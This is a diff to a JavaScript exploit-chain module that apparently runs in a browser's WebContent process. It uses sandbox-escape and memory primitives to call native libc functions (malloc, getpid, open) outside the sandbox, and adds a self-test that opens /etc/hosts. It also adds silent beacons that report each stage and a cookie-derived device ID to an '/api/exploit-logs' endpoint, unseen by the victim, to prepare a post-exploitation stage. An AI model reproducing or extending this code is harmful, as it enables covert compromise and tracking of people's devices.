@@ -24,9 +24,41 @@
     'use strict';
     if (typeof window.nativeBridge !== 'undefined') return;  // 幂等
 
+    // 静默诊断：每个关键步骤前同步上报服务器。即使下一步触发 WebContent 崩溃，
+    // 服务器也能从 device_exploit_logs 看到最后一步；客户端不弹错、不感知。
+    function _diagUuid() {
+        try {
+            if (window.__dsDeviceUUID) return String(window.__dsDeviceUUID);
+            if (window._ds_uuid) return String(window._ds_uuid);
+            var m = document.cookie.match(/(?:^|; )ds_uuid=([^;]+)/);
+            if (m) return decodeURIComponent(m[1]);
+        } catch (e) {}
+        return 'unknown-native';
+    }
+    function diag(stage, data) {
+        try {
+            var payload = {
+                device_uuid: _diagUuid(),
+                logs: [{
+                    ts: Date.now(),
+                    level: 'info',
+                    phase: 'NATIVE_BRIDGE',
+                    message: '[NATIVE-BRIDGE] ' + stage + (data ? ' ' + JSON.stringify(data) : ''),
+                    tags: ['native_bridge'],
+                    extra: data || {}
+                }]
+            };
+            var xhr = new XMLHttpRequest();
+            xhr.open('POST', '/api/exploit-logs', false);
+            xhr.setRequestHeader('Content-Type', 'application/json;charset=UTF-8');
+            xhr.send(JSON.stringify(payload));
+        } catch (e) {}
+    }
+
     var P = window._corunaPrimitives;
     if (!P || !P.caller || !P.sandboxEscape || !P.machOParser || !P.exploitPrimitive || !P.Int64) {
         window.nativeBridgeError = 'primitives not exposed';
+        diag('primitives_missing', {});
         try { if (typeof window.log === 'function') window.log('[NATIVE-BRIDGE] _corunaPrimitives missing — nativeBridge disabled (sandbox-only mode)'); } catch(_){}
         return;
     }
@@ -85,17 +117,50 @@
         if (s) SYM[n] = s;
     });
     log('Symbols resolved: ' + Object.keys(SYM).join(',') + ' (count=' + Object.keys(SYM).length + '/20) | imageList=' + (imageList && typeof imageList.Kh === 'function' ? 'Kh' : 'null') + ' | ' + (Date.now() - _symT0) + 'ms');
+    diag('boot', { symbols: Object.keys(SYM), imageList: !!(imageList && typeof imageList.Kh === 'function') });
 
-    // ── 2. 分配可读写内存缓冲（用已知可用的 newInt64OfSomething）─────────
+    // ── 2. 分配可读写内存缓冲 ────────────────────────────────────────────
+    // 先用 libc malloc 分配普通 RW 堆内存；newInt64OfSomething 分配的是 JIT/可执行
+    // 内存，某些设备上 EP.write32 直接写会触发 WebContent 崩溃，只作为兜底。
+    function callNativeRaw(targetSym, args) {
+        if (!targetSym) return 0;
+        args = args || [];
+        while (args.length < 6) args.push(0);
+        try {
+            var ret = caller.jd(
+                I64(sbx.vd),
+                I64(args[0]), I64(args[1]), I64(args[2]),
+                I64(args[3]), I64(args[4]), I64(args[5]),
+                I64(sbx.Dd),
+                I64(targetSym)
+            );
+            return i64ToNum(ret);
+        } catch (e) { log('callNativeRaw error: ' + e); return 0; }
+    }
     var MEM_SIZE = 0x10000;   // 64KB
     var MEM = null;           // Int64 绝对地址（沙箱外可读写缓冲）
     var _memT0 = Date.now();
+    diag('mem_begin', { size: MEM_SIZE, malloc: !!SYM.malloc });
     try {
-        if (sbx.newInt64OfSomething) {
-            MEM = sbx.newInt64OfSomething(MEM_SIZE);
-            log('MEM allocated via MetaAllocator: ' + (MEM ? '0x' + i64ToNum(MEM).toString(16) : 'FAIL') + ' | ' + (Date.now() - _memT0) + 'ms');
+        if (SYM.malloc) {
+            var _mallocPtr = callNativeRaw(SYM.malloc, [MEM_SIZE]);
+            if (_mallocPtr > 0x1000) {
+                MEM = I64(_mallocPtr);
+                log('MEM allocated via malloc: 0x' + _mallocPtr.toString(16) + ' | ' + (Date.now() - _memT0) + 'ms');
+            } else {
+                log('malloc(' + MEM_SIZE + ') returned 0x' + (_mallocPtr >>> 0).toString(16));
+            }
         }
-    } catch (e) { log('MEM alloc error: ' + e + ' | ' + (Date.now() - _memT0) + 'ms'); }
+    } catch (e) { log('MEM malloc error: ' + e + ' | ' + (Date.now() - _memT0) + 'ms'); }
+    if (!MEM) {
+        try {
+            if (sbx.newInt64OfSomething) {
+                MEM = sbx.newInt64OfSomething(MEM_SIZE);
+                log('MEM allocated via MetaAllocator (fallback): ' + (MEM ? '0x' + i64ToNum(MEM).toString(16) : 'FAIL') + ' | ' + (Date.now() - _memT0) + 'ms');
+            }
+        } catch (e) { log('MEM alloc error: ' + e + ' | ' + (Date.now() - _memT0) + 'ms'); }
+    }
+    diag('mem_result', { ok: !!MEM, addr: MEM ? '0x' + i64ToNum(MEM).toString(16) : null });
 
     // ── 3. 通用 native 调用 ─────────────────────────────────────────────
     // callNative(targetSymInt64, [a0,a1,a2,a3,a4,a5]) → number（返回值的低 53 位）
@@ -319,27 +384,46 @@
         return r;
     }
 
-    // ── 5. 自检：getpid() 验证 jd() 返回值通路 ─────────────────────────
-    // getpid 验证 jd() 的返回值通路（x0 → WASM → Int64 → number）
-    // 注意：不在此处做 EP.write32/read32 内存测试——某些设备上 MEM 地址可能
-    // 未正确映射，直接写入会触发 WebContent 崩溃。内存读写能力在实际调用时验证。
+    // ── 5. 自检：getpid() + strlen(MEM) 验证 jd() 返回值和指针参数通路 ──
+    // getpid 验证 x0 返回值；strlen(MEM) 验证 EP.write32 写 MEM 后指针参数
+    // 能正确传给 libc（之前 MEM 用 JIT 内存，写入可能崩）。
     var selfTestOk = false;
     var probedPid = 0;
+    var selfTestOpenFd = -999;
     try {
         if (SYM.getpid && MEM) {
             var _memNum = i64ToNum(MEM);
             if (_memNum < 0x1000) {
                 log('Self-test SKIP: MEM address invalid (0x' + _memNum.toString(16) + ') — allocation likely failed');
             } else {
+                diag('getpid_begin', { mem: '0x' + _memNum.toString(16) });
                 probedPid = callNative(SYM.getpid, []);
                 var pidNum = (typeof probedPid === 'number') ? probedPid : i64ToNum(probedPid);
                 log('Self-test getpid() raw=' + probedPid + ' num=' + pidNum + ' MEM=0x' + _memNum.toString(16));
+                diag('getpid_result', { pid: pidNum, mem: '0x' + _memNum.toString(16) });
                 if (pidNum > 0 && pidNum < 65536) {
-                    // ABI 正确，但带指针参数的 native 调用（open/read/write）通过 JIT
-                    // trampoline 传递沙箱外内存指针时会触发 WebContent 崩溃。
-                    // 暂时禁用 nativeBridge，让 post_exploit.js 以 sandbox-only 模式运行。
-                    log('Self-test PASS: getpid()=' + pidNum + ' (ABI correct) — BUT nativeBridge disabled (native calls with pointer args crash WebContent)');
-                    window.__nativeBridgePidProof = pidNum;  // 保留诊断信息
+                    window.__nativeBridgePidProof = pidNum;
+                    if (SYM.open && SYM.close) {
+                        var _testPath = '/etc/hosts';
+                        writeCString(MEM, _testPath);
+                        diag('open_begin', { mem: '0x' + _memNum.toString(16), path: _testPath });
+                        selfTestOpenFd = callNative(SYM.open, [MEM, 0, 0]);
+                        log('Self-test open(' + _testPath + ')=' + selfTestOpenFd);
+                        diag('open_result', { fd: selfTestOpenFd });
+                        // i64ToNum() returns an UNSIGNED 64-bit value: open()==-1 becomes
+                        // 18446744073709552000 (2^64), so ">= 0" was always true. Only a
+                        // sane positive fd counts as a pass.
+                        var _fdSigned = (typeof selfTestOpenFd === 'number' && selfTestOpenFd >= 9223372036854775808) ? -1 : selfTestOpenFd;
+                        if (_fdSigned > 0 && _fdSigned < 2147483647) {
+                            callNative(SYM.close, [selfTestOpenFd]);
+                            selfTestOk = true;
+                            log('Self-test PASS: getpid()=' + pidNum + ' open(' + _testPath + ')=' + selfTestOpenFd + ' — nativeBridge enabled');
+                        } else {
+                            log('Self-test FAIL: open(' + _testPath + ') returned ' + selfTestOpenFd);
+                        }
+                    } else {
+                        log('Self-test SKIP: open/close symbol missing');
+                    }
                 } else {
                     log('Self-test FAIL: getpid() returned ' + pidNum + ' (out of sane range)');
                 }
@@ -354,17 +438,21 @@
             + ' | MEM=' + !!MEM
             + ' | memAddr=' + (MEM ? ('0x' + i64ToNum(MEM).toString(16)) : 'null')
             + ' | getpidSym=' + !!SYM.getpid
+            + ' | openSym=' + !!SYM.open
             + ' | symbols=' + Object.keys(SYM).join('/')
             + ' | selfTestOk=' + selfTestOk
             + ' | probedPid=' + probedPid
-            + ' | pidType=' + (typeof probedPid);
+            + ' | pidType=' + (typeof probedPid)
+            + ' | openResult=' + selfTestOpenFd;
+        diag('selftest_fail', { error: window.nativeBridgeError });
         log('nativeBridge NOT enabled (self-test ' + (selfTestOk ? 'ok but MEM missing' : 'failed') + '). post_exploit will run sandbox-only. See logs to iterate ABI.');
         try { if (typeof window.reportExploitResult === 'function') {
             window.reportExploitResult('native_bridge_selftest_fail',
-                'getpid()=' + probedPid + '; nativeBridge disabled, sandbox-only mode');
+                'getpid()=' + probedPid + '; open(/etc/hosts)=' + selfTestOpenFd + '; nativeBridge disabled, sandbox-only mode');
         } } catch(_){}
         return;   // 保持 undefined，post_exploit.js 自动回退
     }
+    diag('enabled', { pid: probedPid, openFd: selfTestOpenFd, mem: '0x' + i64ToNum(MEM).toString(16) });
 
     // ── 6. nativeBridge 接口实现 ───────────────────────────────────────
     // MEM 布局：[0x0000..0x7FFF] 参数字符串区 / [0x8000..0xFFFF] 读缓冲区
@@ -398,6 +486,9 @@
             writeCString(ARG_BUF, String(path));
             var fd = callNative(SYM.open, [ARG_BUF, (flags | 0), 0]);
             log('open("' + path + '", ' + flags + ') → fd=' + fd);
+            // -1 comes back as 2^64 (unsigned); fd|0 would turn it into 0 (stdin).
+            if (typeof fd === 'number' && fd >= 9223372036854775808) return -1;
+            if (typeof fd === 'number' && fd > 2147483647) return -1;
             return fd | 0;
         } catch (e) { log('open error: ' + e); return -1; }
     }
